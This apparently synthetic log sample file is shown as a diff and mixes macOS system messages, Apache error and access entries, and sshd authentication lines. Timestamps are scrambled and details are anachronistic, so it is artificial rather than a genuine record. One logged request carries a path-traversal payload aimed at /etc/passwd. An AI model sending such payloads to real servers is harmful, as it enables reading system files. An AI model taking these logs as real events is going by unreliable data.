+Jul 2 10:40:07 calvisitor-10-105-163-202 GoogleSoftwareUpdateAgent[32012]: Checking for updates for "com.google.Keystone"
+Jul 4 23:22:09 calvisitor-10-105-162-105 Microsoft Word[14463]: Cocoa scripting error for '0x006d0002': four character codes must be four characters long.
+Jul 1 11:49:30 authorMacBook-Pro Dropbox[24019]: [0701/114930:WARNING:dns_config_service_posix.cc(306)] Failed to read DnsConfig.
+Jul 3 11:31:49 authorMacBook-Pro com.apple.WebKit.WebContent[32778]: [11:31:49.593] itemasync_CopyProperty signalled err=-12785 (kFigBaseObjectError_Invalidated)
+Jul 1 09:00:55 calvisitor-10-105-160-95 kernel[0]: IOThunderboltSwitch<0>(0x0)::listenerCallback - Thunderbolt HPD packet for route = 0x0 port = 11 unplug = 0
+Jul 7 03:36:32: IOThunderboltSwitch<0>(0x0)::listenerCallback - Thunderbolt HPD packet for route = 0x0 port = 11 unplug = 0
+Jul 1 09:02:26 calvisitor-10-105-160-95 kernel[0]: ARPT: 620701.011328: AirPort_Brcm43xx::syncPowerState: WWEN[enabled]
+Jul 1 09:02:26 authorMacBook-Pro kernel[0]: ARPT: 620702.879952: AirPort_Brcm43xx::platformWoWEnable: WWEN[disable]
+Jul 1 09:04:33 calvisitor-10-105-160-95 kernel[0]: ARPT: 620750.434035: wl0: wl_update_tcpkeep_seq: Original Seq: 3226706533, Ack: 3871687177, Win size: 4096
+Jul 1 09:39:57 calvisitor-10-105-160-95 kernel[0]: ARPT: 621490.858770: wl0: wl_update_tcpkeep_seq: Updated seq/ack/win from UserClient Seq 2119064372, Ack 3325040593, Win size 278
+Jul 1 09:33:13 calvisitor-10-105-160-95 kernel[0]: ARPT: 621342.242614: AirPort_Brcm43xx::platformWoWEnable: WWEN[enable]
+Jul 1 09:03:13 calvisitor-10-105-160-95 kernel[0]: ARPT: 620749.901374: IOPMPowerSource Information: onSleep, SleepType: Normal Sleep, 'ExternalConnected': Yes, 'TimeRemaining': 0
+Jul 1 09:31:48 authorMacBook-Pro kernel[0]: AirPort: Link Up on en0
+Jul 1 09:23:26 calvisitor-10-105-160-95 kernel[0]: AirPort: Link Down on awdl0. Reason 1 (Unspecified).
+Jul 1 09:04:33 authorMacBook-Pro kernel[0]: ARPT: 620752.337198: ARPT: Wake Reason: Wake on Scan offload
+Jul 1 09:22:25 kernel[0]: IO80211AWDLPeerManager::setAwdlAutoMode Resuming AWDL
+Jul 1 11:44:26 kernel[0]: IO80211AWDLPeerManager::setAwdlOperatingMode Setting the AWDL operation mode from SUSPENDED to AUTO
+Jul 1 09:19:03 calvisitor-10-105-160-95 kernel[0]: AppleCamIn::systemWakeCall - messageType = 0xE0000340
+Jul 1 09:24:13 calvisitor-10-105-160-95 kernel[0]: PM response took 2010 ms (54, powerd)
+Jul 1 10:08:20 calvisitor-10-105-160-95 kernel[0]: en0: channel changed to 1
+Jul 1 09:41:34 calvisitor-10-105-160-95 kernel[0]: en0::IO80211Interface::postMessage bssid changed
+Jul 1 11:51:02 authorMacBook-Pro kernel[0]: [HID] [ATC] AppleDeviceManagementHIDEventService::processWakeReason Wake reason: Host (0x01)
+Jul 3 00:02:22 authorMacBook-Pro kernel[0]: Bluetooth -- LE is supported - Disable LE meta event
+Jul 1 11:49:29 authorMacBook-Pro kernel[0]: USBMSC Identifier (non-unique): 000000000820 0x5ac 0x8406 0x820, 3
+Jul 1 09:03:11 calvisitor-10-105-160-95 mDNSResponder[91]: mDNS_DeregisterInterface: Frequent transitions for interface awdl0 (FE80:0000:0000:0000:D0BD:89FF:FE93:6431)
+Jul 1 09:32:14 calvisitor-10-105-160-95 networkd[195]: -[NWConcrete_nw_connection cancel] [74.1] CrazyIvan: 0, 0
+Jul 1 10:20:17 calvisitor-10-105-160-95 networkd[195]: -[NWConcrete_nw_write_request reportError:] [128.1 63.245.215.54:443 failed path (null)] caught error: [60] Operation timed out (torpedo log)
+Jul 1 09:19:03 authorMacBook-Pro configd[53]: setting hostname to "authorMacBook-Pro.local"
+Jul 4 06:52:58 authorMacBook-Pro configd[53]: network changed: v4(en0-:10.105.162.105) v6(en0-:2607:f140:6000:8:c6b3:1ff:fecd:467f) DNS- Proxy-
+Jul 1 09:04:37 authorMacBook-Pro symptomsd[215]: __73-[NetworkAnalyticsEngine observeValueForKeyPath:ofObject:change:context:]_block_invoke unexpected switch value 2
+Jul 1 11:46:16 calvisitor-10-105-160-95 symptomsd[215]: -[NetworkAnalyticsEngine _writeJournalRecord:fromCellFingerprint:key:atLOI:ofKind:lqm:isFaulty:] Hashing of the primary key failed. Dropping the journal record.
+Jul 1 09:29:02 calvisitor-10-105-160-95 sandboxd[129] ([31211]): com.apple.Addres(31211) deny network-outbound /private/var/run/mDNSResponder
+Jul 1 11:24:45 calvisitor-10-105-160-95 secd[276]: securityd_xpc_dictionary_handler cloudd[326] copy_matching Error Domain=NSOSStatusErrorDomain Code=-50 "query missing class name" (paramErr: error in user parameter list) UserInfo={NSDescription=query missing class name}
+Jul 1 09:19:13 calvisitor-10-105-160-95 com.apple.cts[258]: com.apple.icloud.fmfd.heartbeat: scheduler_evaluate_activity told me to run this job; however, but the start time isn't for 439034 seconds. Ignoring.
+Jul 1 10:08:21 authorMacBook-Pro corecaptured[31313]: CCFile::captureLog Received Capture notice id: 1498928900.759059, reason = AuthFail:sts:5_rsn:0
+Jul 1 11:46:21 authorMacBook-Pro UserEventAgent[43]: Captive: CNPluginHandler en0: Evaluating
+Jul 1 10:46:47 calvisitor-10-105-160-95 sharingd[30299]: 10:46:47.425 : BTLE scanner Powered On
+Jul 1 11:29:32 calvisitor-10-105-160-95 locationd[82]: Location icon should now be in state 'Inactive'
+Jul 6 08:43:14 calvisitor-10-105-163-253 locationd[82]: NETWORK: requery, 0, 0, 0, 0, 302, items, fQueryRetries, 0, fLastRetryTimestamp, 521048292.6
+Jul 1 11:45:00 calvisitor-10-105-160-95 AddressBookSourceSync[32616]: -[ABCNContactUpdate addAttribute:value:]: unrecognized attribute identifier: com.apple.Contact.AlternateBirthday
+Jul 1 09:29:02 authorMacBook-Pro AddressBook.InternetAccountsBridge[31211]: [Accounts] dnssd_client_stub ConnectToServer: connect()-> No such file or directory
+Jul 1 10:13:58 authorMacBook-Pro QQ[10018]: FA||Url||Network Connection Error: 0, url: http://active.clearday.com.cn/v2/get_config?appid=10018
+Jul 1 09:47:11 authorMacBook-Pro QQ[10018]: Button report: id[4562], name[MainPanel_Tab_Contact], action[click]
+Jul 3 13:25:40 authorMacBook-Pro QQ[10018]: VoIP: Close session for account 12345678, reason: User Hangup
+Jul 1 10:13:58 authorMacBook-Pro Dropbox[283]: (Error) DropboxDNS: Failed to read DNS configuration. Error Domain=NSPOSIXErrorDomain Code=2 "No such file or directory"
+Jul 1 11:20:44 calvisitor-10-105-160-95 GoogleSoftwareUpdateAgent[32481]: Checking for updates (for user: 501)...
+Jul 3 13:25:31 authorMacBook-Pro WindowServer[182]: WindowServer: WindowServer-ping-timeout: server is not responding, 10.000000 seconds since last ping.
+Jul 4 15:42:19 authorMacBook-Pro WindowServer[182]: CGXSScreenCapture: (User Event) Screen capture triggered, saving to /Users/author/Desktop/Screen Shot 2017-07-04 at 3.42.19 PM.png
+Jul 1 10:15:22 authorMacBook-Pro iconservicesagent[291]: Failed to generate image for identifier: com.apple.Safari, error: Error Domain=NSOSStatusErrorDomain Code=-50 "paramErr: error in user parameter list"
+Jul 1 10:15:22 authorMacBook-Pro quicklookd[31402]: Error receiving specialized icon from iconservicesagent: Error Domain=com.apple.IconServices Code=1 "The operation couldn’t be completed."
+Jul 1 11:04:12 calvisitor-10-105-160-95 Safari[32104]: TLS Error: transport_opt_stats_manager_get_session_stats failed for session 0x7fb36a51d2e0, error: -1
+Jul 1 11:24:12 authorMacBook-Pro Preview[32581]: Warning: Font 'Helvetica' has an invalid format and will be ignored by the rendering engine.
+Jul 1 09:31:04 calvisitor-10-105-160-95 CalendarAgent[288]: CalDAV: The server returned an invalid XML response. Refusing to parse the CalDAV resource for account: 5C82A2B2-D4A4-4A82-9388-1234567890AB
+Jul 1 09:23:26 authorMacBook-Pro kernel[0]: hfs: mounted Macintosh HD on device bdev(1, 1)
+Jul 1 11:39:47 authorMacBook-Pro kernel[0]: hfs: unmount initiated on Macintosh HD
+Jul 4 15:45:10 authorMacBook-Pro kernel[0]: hfs: checking volume 'Data' (early check)
+Jul 1 11:49:29 authorMacBook-Pro kernel[0]: hfs: mounted Macintosh HD on device root_device
+Jul 1 11:49:30 authorMacBook-Pro kernel[0]: hfs: unmount initiated on /Volumes/Recovery HD
+Jul 1 09:00:55 authorMacBook-Pro kernel[0]: [BluetoothHostController][start] -- success
+Jul 8 07:31:20 calvisitor-10-105-162-124 kernel[0]: Bluetooth -- LE is supported - available
+Jul 1 10:46:47 calvisitor-10-105-160-95 kernel[0]: Bluetooth: [MTL] Page Scan Interval: 2048, Window: 18
+Jul 1 10:13:39 authorMacBook-Pro kernel[0]: Bluetooth: [UserClient] setConfiguration -- config = 0x1
+Jul 1 11:51:02 authorMacBook-Pro kernel[0]: [Bluetooth][Controller] SendHCIRequest: Timeout waiting for event 0x0e (Read Remote Version Information)
+Jul 1 11:51:02 authorMacBook-Pro loginwindow[95]: Login Window Started Security Agent
+Jul 1 12:15:33 authorMacBook-Pro loginwindow[95]: USER_PROCESS: 95 console
+Jul 1 10:13:39 authorMacBook-Pro loginwindow[93]: Login Window Started (with authbound)
+Jul 1 11:24:45 authorMacBook-Pro loginwindow[93]: -[LWDisplayManager showLoginWindow]
+Jul 3 13:31:32 authorMacBook-Pro loginwindow[93]: Session checked in: logout has been requested.
+Jul 4 15:42:19 authorMacBook-Pro SecurityAgent[31405]: User info context values set for author
+Jul 1 09:23:26 calvisitor-10-105-160-95 diskarbitrationd[43]: DiskDisappeared('disk1s1', 'Macintosh HD')
+Jul 1 10:13:39 authorMacBook-Pro fseventsd[48]: fseventsd: logging to /Volumes/Data/.fseventsd/0000000000a1b2c3
+Jul 1 11:24:45 authorMacBook-Pro com.apple.xpc.launchd[1] (com.apple.AddressBook.InternetAccountsBridge[31211]): Service exited with abnormal code: 1
+Jul 4 15:42:19 calvisitor-10-105-160-95 kernel[0]: lowswap: over the limit; killing process 31405 (SecurityAgent) to free up memory.
+Jul 1 09:31:04 authorMacBook-Pro ReportCrash[31215]: Saved crash report for QQ[10018] version 5.5.1 (24867) to /Users/author/Library/Logs/DiagnosticReports/QQ_2017-07-01-093104_authorMacBook-Pro.crash
+Jul 4 15:42:19 calvisitor-10-105-160-95 kernel[0]: memorystatus: killing_highest_process_avg_footprint: killing process 31405 [SecurityAgent] (per-process limit) 2356 KB
+Jul 4 15:42:20 authorMacBook-Pro kernel[0]: vm_pageout_scan: 230982 pages scanned, 140322 pages compressed, 5032 pages swapped out to disk
+Jul 1 11:49:29 calvisitor-10-105-160-95 QQ[10018]: tcp_connection_destination_perform_socket_connect 19110 connectx to 183.57.48.75:80@0 failed: [50] Network is down
+Jul 3 13:31:35 calvisitor-10-105-160-237 CrashReporterSupportHelper[252]: Internal name did not resolve to internal address!
+Jul 1 09:35:27 calvisitor-10-105-160-95 mDNSResponder[91]: mDNS_DeregisterInterface: Frequent transitions for interface en0 (2607:F140:6000:0008:C6B3:01FF:FECD:467F)
+Jul 1 11:49:29 calvisitor-10-105-160-95 kernel[0]: AirPort: Link Down on en0. Reason 8 (Disassociated because station leaving).
+Jul 1 09:00:55 authorMacBook-Pro kernel[0]: AppleSMC: [Error] SMC::smcReadKeyAction ERROR: kSMCKeyNotFound(0x84) fKeyHashTable=0x0
+Jul 3 13:25:31 authorMacBook-Pro kernel[0]: CPU Tuning: Thermal throttling active. System performance limited to 50% to reduce heat.
+Jul 1 10:46:47 authorMacBook-Pro kernel[0]: Graphics hardware error: GPURestart occurred, reason: Hang in general-purpose command stream.
+Jul 3 13:25:31 authorMacBook-Pro WindowServer[182]: CGXDisplayDidWakeNotification: [1234567890] Display 0x4270a40: Unit 0; ColorProfile "Color LCD"; Note: No hardware acceleration available.
+Jul 1 10:15:22 authorMacBook-Pro kernel[0]: System Clock: Local time adjusted by -0.152344 seconds. New time: 1498904122.827311
+Jul 1 11:20:44 calvisitor-10-105-160-95 timed[152]: Error: ntpd failed to synchronize with time.apple.com (17.253.2.125) after 3 attempts. Error: 0x80000001=====================
+Apache Logs 
+===========
+[Sun Dec 04 04:47:44 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 04:51:09 2005] [notice] jk2_init() Found child 6728 in scoreboard slot 6
+[Sun Dec 04 04:51:38 2005] [notice] jk2_init() Found child 6733 in scoreboard slot 7
+[Sun Dec 04 04:51:09 2005] [notice] jk2_init() Found child 6726 in scoreboard slot 8
+[Sun Dec 04 04:51:38 2005] [notice] jk2_init() Found child 6734 in scoreboard slot 9
+[Sun Dec 04 04:51:08 2005] [notice] jk2_init() Found child 6725 in scoreboard slot 10
+[Sun Dec 04 05:04:03 2005] [notice] jk2_init() Found child 8765 in scoreboard slot 11
+[Sun Dec 04 05:04:03 2005] [notice] jk2_init() Found child 8766 in scoreboard slot 12
+[Sun Dec 04 17:43:08 2005] [notice] jk2_init() Found child 1568 in scoreboard slot 13
+[Sun Dec 04 04:47:44 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 06:02:02 2005] [error] mod_jk child workerEnv in error state 7
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] Directory index forbidden by rule: /var/www/html/
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard
+[Sun Dec 04 20:47:16 2005] [error] mod_jk child init 1 -2
+[Mon Dec 05 18:37:53 2005] [error] workerEnv.nane() slot 0 shutdown
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Error - null bbuf
+[Sun Dec 04 04:47:44 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 04:51:08 2005] [notice] jk2_init() Found child 6725 in scoreboard slot 10
+[Sun Dec 04 05:04:03 2005] [notice] jk2_init() Found child 8765 in scoreboard slot 11
+[Sun Dec 04 04:47:44 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 06:02:02 2005] [error] mod_jk child workerEnv in error state 7
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard
+[Sun Dec 04 20:47:16 2005] [error] mod_jk child init 1 -2
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Error - null bbuf
+[Mon Dec 05 18:37:53 2005] [error] workerEnv.nane() slot 0 shutdown
+[Sun Dec 04 04:51:14 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 04:51:18 2005] [error] mod_jk child workerEnv in error state 6
+[Mon Dec 05 19:00:44 2005] [error] mod_jk child workerEnv in error state 6
+[Mon Dec 05 19:00:44 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 04:51:08 2005] [notice] jk2_init() Found child 6725 in scoreboard slot 10
+[Sun Dec 04 04:51:09 2005] [notice] jk2_init() Found child 6726 in scoreboard slot 8
+[Sun Dec 04 04:51:09 2005] [notice] jk2_init() Found child 6728 in scoreboard slot 6
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] Directory index forbidden by rule: /var/www/html/
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] Directory index forbidden by rule: /var/www/html/
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard
+[Sun Dec 04 20:47:16 2005] [error] mod_jk child init 1 -2
+[Sun Dec 04 04:47:44 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 04:47:44 2005] [error] mod_jk child workerEnv in error state 6
+[Mon Dec 05 19:00:44 2005] [error] mod_jk child workerEnv in error state 6
+[Mon Dec 05 19:00:44 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 06:01:57 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 06:02:02 2005] [error] mod_jk child workerEnv in error state 7
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard
+[Sun Dec 04 20:47:16 2005] [error] mod_jk child init 1 -2
+[Mon Dec 05 18:37:53 2005] [error] workerEnv.nane() slot 0 shutdown
+[Mon Dec 05 18:37:53 2005] [error] workerEnv.nane() slot 1 shutdown
+[Mon Dec 05 19:11:04 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Mon Dec 05 19:11:04 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 04:51:14 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 04:51:08 2005] [notice] jk2_init() Found child 6725 in scoreboard slot 10
+[Sun Dec 04 04:51:14 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 04:51:18 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 05:04:03 2005] [notice] jk2_init() Found child 8765 in scoreboard slot 11
+[Sun Dec 04 05:04:03 2005] [notice] jk2_init() Found child 8766 in scoreboard slot 12
+[Mon Dec 05 19:11:04 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Mon Dec 05 19:11:04 2005] [error] mod_jk child workerEnv in error state 6
+[Mon Dec 05 19:11:07 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Mon Dec 05 19:11:07 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard
+[Sun Dec 04 20:47:16 2005] [error] mod_jk child init 1 -2
+[Sun Dec 04 20:47:16 2005] [notice] workerEnv.init() ok /etc/httpd/conf/workers2.properties
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Error - null bbuf
+[Mon Dec 05 18:37:53 2005] [error] workerEnv.nane() slot 0 shutdown
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Error - null bbuf
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard
+[Sun Dec 04 20:47:16 2005] [error] mod_jk child init 1 -2
+[Mon Dec 05 18:37:53 2005] [error] workerEnv.nane() slot 0 shutdown
+[12/Dec/2005:18:31:08 +0000] "GET /index.html HTTP/1.1" 200 421
+[12/Dec/2005:18:35:12 +0000] "GET /favicon.ico HTTP/1.1" 404 209
+[12/Dec/2005:18:40:05 +0000] "POST /login.php HTTP/1.1" 200 1502
+[12/Dec/2005:19:02:44 +0000] "GET /api/data HTTP/1.1" 500 531
+[12/Dec/2005:19:15:22 +0000] "GET /old-page HTTP/1.1" 301 184
+"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+[12/Dec/2005:20:05:10 +0000] "GET /images/background.jpg HTTP/1.1" 200 1048576
+[12/Dec/2005:20:10:01 +0000] "HEAD /status HTTP/1.1" 200 0
+[Sun Dec 04 07:13:33 2005] [error] [client 222.166.160.184] GET /index.php HTTP/1.1
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] GET /cgi-bin/test.cgi HTTP/1.0
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] Directory index forbidden by rule: /var/www/html/
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] Directory index forbidden by rule: /var/www/html/
+[Dec 10 09:10:45 LabSZ sshd[24434]: Client protocol version 2.0; client software version libssh2_1.4.3
+[Dec 10 07:51:15 LabSZ sshd[24324]: error: Received disconnect from 195.154.37.122: 3: com.jcraft.jsch.JSchException: Auth fail [preauth]
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Error - null bbuf
+[Dec 10 06:55:46 LabSZ sshd[24200]: pam_unix(sshd:auth): check pass; user unknown
+[Dec 10 07:13:33 LabSZ sshd[24227]: Received disconnect from 5.36.59.76: 11:  [preauth]
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] File does not exist: /var/www/html/favicon.ico
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] script not found or unable to stat: /var/www/cgi-bin/login.pl
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] (13)Permission denied: file permissions deny server access: /var/www/html/private/data.txt
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] Directory index forbidden by rule: /var/www/html/
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] Invalid URI in request GET /..%2f..%2fetc/passwd HTTP/1.0
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] request failed: invalid characters in URI
+[Sun Dec 04 04:51:08 2005] [notice] jk2_init() Found child 6725 in scoreboard slot 10
+[Dec 10 07:56:15 LabSZ sshd[24334]: Received disconnect from 103.207.39.165: 11: Closed due to user request. [preauth]
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Error - null bbuf
+[Sun Dec 04 04:47:44 2005] [error] mod_jk child workerEnv in error state 6
+[Sun Dec 04 04:51:09 2005] [notice] jk2_init() Found child 6728 in scoreboard slot 6
+[Dec 10 09:10:48 LabSZ sshd[24434]: Did not receive identification string from 103.99.0.122
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] request failed: malformed HTTP request
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] request failed: invalid characters in header
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] request failed: client sent too large body or headers
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] request failed: invalid method TRACE
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] request failed: unknown method PROPFIND
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] SSL handshake failed: HTTP spoken on HTTPS port; request aborted
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] SSL certificate verification failed: certificate has expired
+[Sun Dec 04 13:46:16 2005] [error] OpenSSL: error:14094418:SSL routines:SSL3_READ_BYTES:tlsv1 alert unknown ca
+[Dec 10 09:10:45 LabSZ sshd[24434]: Connection established: TLSv1.2 ECDHE-RSA-AES256-GCM-SHA384
+[Sun Dec 04 04:51:14 2005] [warn] SSL session cache not configured; using default internal cache
+[Mon Dec 05 19:11:04 2005] [error] [client 61.138.216.82] SSL Library Error: 336032784 error:14080010:SSL routines:SSL3_ACCEPT:library has no ciphers
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] user admin: authentication failure for "/admin": Password Mismatch
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] Digest: user "guest" in realm "Restricted" denied: nonce count variation
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] client denied by server configuration: /var/www/html/internal/
+[Dec 10 06:55:46 LabSZ sshd[24200]: pam_unix(sshd:auth): check pass; user unknown
+[Dec 10 07:51:15 LabSZ sshd[24324]: error: Received disconnect from 195.154.37.122: 3: com.jcraft.jsch.JSchException: Auth fail [preauth]
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] (13)Permission denied: user abdelhak failed to access /var/www/html/config.php
+[Sun Dec 04 13:46:16 2005] [error] (111)Connection refused: proxy: HTTP: attempt to connect to 127.0.0.1:8080 (localhost) failed
+[Mon Dec 05 19:00:44 2005] [error] [client 68.228.3.15] proxy: error reading status line from remote server localhost:8080, referer: http://yoursite.com/
+[Mon Dec 05 19:00:44 2005] [error] [client 68.228.3.15] proxy: Service Unavailable: failure passing request to 127.0.0.1:8080 (localhost)
+[Sun Dec 04 04:47:44 2005] [error] [client 222.166.160.184] proxy: Error reading from remote server returned by /app/login
+[Sun Dec 04 04:47:44 2005] [error] [client 222.166.160.184] (70007)The timeout specified has expired: proxy: error reading status line from remote server
+[Sun Dec 04 06:02:02 2005] [error] proxy: HTTP: disabled connection for (localhost)
+[Sun Dec 04 06:02:02 2005] [error] [client 61.138.216.82] proxy: All workers are busy. Passing request to 127.0.0.1:8080 failed
+[Sun Dec 04 20:47:16 2005] [error] [client 195.154.37.122] (20014)Internal error: proxy: error reading response
+[Sun Dec 04 20:47:16 2005] [error] [client 195.154.37.122] proxy: pass request body failed to 127.0.0.1:8080 (localhost)
+[Sun Dec 04 05:15:09 2005] [debug] mod_rewrite.c(468): [client 222.166.160.184] applying pattern '^/old/(.*)' to uri '/old/index.php'
+[Sun Dec 04 05:15:09 2005] [debug] mod_rewrite.c(468): [client 222.166.160.184] rewrite '/old/index.php' -> '/new/index.php'
+[Mon Dec 05 19:00:56 2005] [debug] mod_rewrite.c(468): [client 68.228.3.15] explicitly forcing redirect with http://www.site.com/new/index.php
+[Mon Dec 05 19:00:56 2005] [debug] mod_rewrite.c(468): [client 68.228.3.15] trying to replace context docroot /var/www/html with prefix
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] Redirection limit for proxy:http://localhost:8080/ exceeded - recurrent loop?
+[Sun Dec 04 17:34:57 2005] [debug] mod_rewrite.c(468): [client 61.138.216.82] maximum number of internal redirects reached. Last URI: /index.php
+[Sun Dec 04 20:47:16 2005] [debug] mod_rewrite.c(468): [client 195.154.37.122] RewriteCond: input='OFF' pattern='on' => not-matched
+[Dec 10 09:10:48 LabSZ] [debug] mod_rewrite.c(468): internal redirect with /index.php [INTERNAL REDIRECT]
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] (13)Permission denied: exec of '/var/www/cgi-bin/test.cgi' failed
+[Sun Dec 04 05:15:09 2005] [error] [client 222.166.160.184] script not found or unable to stat: /var/www/cgi-bin/missing_script.pl
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] Script timed out before returning headers: /var/www/cgi-bin/long_running.py
+[Mon Dec 05 19:00:56 2005] [error] [client 68.228.3.15] (70007)The timeout specified has expired: ap_content_length_filter: apr_bucket_read() failed
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] Premature end of script headers: index.cgi
+[Sun Dec 04 17:34:57 2005] [error] [client 61.138.216.82] Malformed message from script: Bad header: /var/www/cgi-bin/error_script.sh
+[Sun Dec 04 20:47:16 2005] [error] [client 195.154.37.122] (cgi) PHP Fatal error:  Uncaught Error: Call to undefined function in /var/www/html/script.php:12
+[Sun Dec 04 20:47:16 2005] [error] [client 195.154.37.122] (cgi) /usr/bin/perl: symbol lookup error: /lib/libperl.so: undefined symbol
+[Dec 10 09:10:48 LabSZ] [error] [client 103.99.0.122] suexec policy violation: see suexec log for more details: /var/www/cgi-bin/user_script.cgi
+[Sun Dec 04 04:51:10 2005] [error] server reached MaxRequestWorkers setting, consider raising the MaxRequestWorkers setting
+[Sun Dec 04 04:51:10 2005] [warn] AH00113: MaxRequestWorkers of 150 allowed 150 connections, which is currently full
+[Mon Dec 05 18:37:53 2005] [error] (12)Cannot allocate memory: mod_jk: Memory allocation failed for workerEnv
+[Mon Dec 05 18:37:53 2005] [crit] AH00120: apr_palloc failed to allocate 1048576 bytes
+[Sun Dec 04 06:02:02 2005] [error] (24)Too many open files: AH00052: make_sock: unable to listen for connections on address [::]:80
+[Sun Dec 04 06:02:02 2005] [crit] (24)Too many open files: accept: (client socket retrieval failed)
+[Sun Dec 04 20:47:16 2005] [error] jk2_init() Can't find child 2082 in scoreboard (Possible scoreboard corruption or size limit)
+[Dec 10 09:10:48 LabSZ] [error] (11)Resource temporarily unavailable: AH00484: fork: Unable to fork new process
+[Sun Dec 04 13:46:16 2005] [warn] (11)Resource temporarily unavailable: apr_socket_accept: (possible listen queue overflow)
+[Wed Apr 01 14:10:05 2026] [info] [client 192.168.1.50] Request header read timeout
+[Wed Apr 01 14:10:10 2026] [info] [client 192.168.1.50] Request body read timeout
+[Sun Dec 04 13:46:16 2005] [error] ajp_get_reply::jk_ajp_common.c (1507): Timeout while waiting for reply from worker
+[Wed Apr 01 15:22:11 2026] [debug] mod_ratelimit.c(122): [client 222.166.160.184] client exceeded rate limit, pausing transmission
+[01/Apr/2026:15:30:08 +0000] "GET /styles.css HTTP/1.1" 200 1240 (Deflate: 75% compressed)
+[01/Apr/2026:15:30:10 +0000] "GET /image.jpg HTTP/1.1" 200 45210 (Deflate: skipped - image/jpeg)
+[Wed Apr 01 15:35:00 2026] [debug] mod_deflate.c(544): [client 68.228.3.15] Zlib: compressed 5402 to 1210 bytes
+[01/Apr/2026:16:05:12 +0000] [client 61.138.216.82] "GET /logo.png HTTP/1.1" 200 5401 [Cache: HIT]
+[01/Apr/2026:16:05:15 +0000] [client 61.138.216.82] "GET /dynamic.php HTTP/1.1" 200 890 [Cache: MISS]
+[01/Apr/2026:16:10:01 +0000] [client 195.154.37.122] "GET /index.html HTTP/1.1" 304 - [Cache: REVALIDATE]
+[Wed Apr 01 16:12:44 2026] [debug] mod_cache.c(1202): cache: /private/data.json not cached. Reason: Query string present or Cache-Control: no-store
+[01/Apr/2026:22:15:09 +0100] "GET /cgi-bin/test.cgi HTTP/1.0" 200 451
+[01/Apr/2026:22:15:12 +0100] "GET /index.html HTTP/1.1" 200 12402
+[01/Apr/2026:22:16:01 +0100] "GET /static/css/main.css HTTP/2.0" 200 3501
+[01/Apr/2026:22:17:44 +0100] "GET /api/v1/update HTTP/3" 200 152
+[01/Apr/2026:22:18:30 +0100] [error] [client 61.138.216.82] Invalid HTTP version: HTTP/0.9
+[Wed Apr 01 22:20:05 2026] [debug] mod_headers.c(844): [client 192.168.1.50] header: Setting 'X-Content-Type-Options' to 'nosniff'
